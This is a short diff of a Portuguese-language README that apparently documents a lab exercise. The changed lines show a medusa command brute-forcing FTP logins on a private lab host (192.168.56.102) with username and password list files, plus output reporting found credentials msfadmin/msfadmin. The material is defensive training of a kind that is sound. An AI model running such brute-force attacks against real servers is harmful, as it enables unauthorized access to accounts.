@@ -67,10 +67,9 @@ de prevenção.
 - Ataque de força utilizando a ferramenta **medusa** via ftp utilizando os arquivos usuarios e senhas criadas:
        - ** medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6**
 
-  A mensagem a seguir mostra o usuário e a senha de entrada:
+  A mensagem a seguir mostra o usuário e a senha de acesso ao servidor ftp:
 
-  
-  027-01-02 12:18:40 ACCOUNT FOUND: **[ftp]** Host: **192.168.56.102** User: **msfadmin** Password: **msfadmin** [SUCCESS]
+     027-01-02 12:18:40 ACCOUNT FOUND: **[ftp]** Host: **192.168.56.102** User: **msfadmin** Password: **msfadmin** [SUCCESS]
 
   
 ## 👨‍💻 Autor
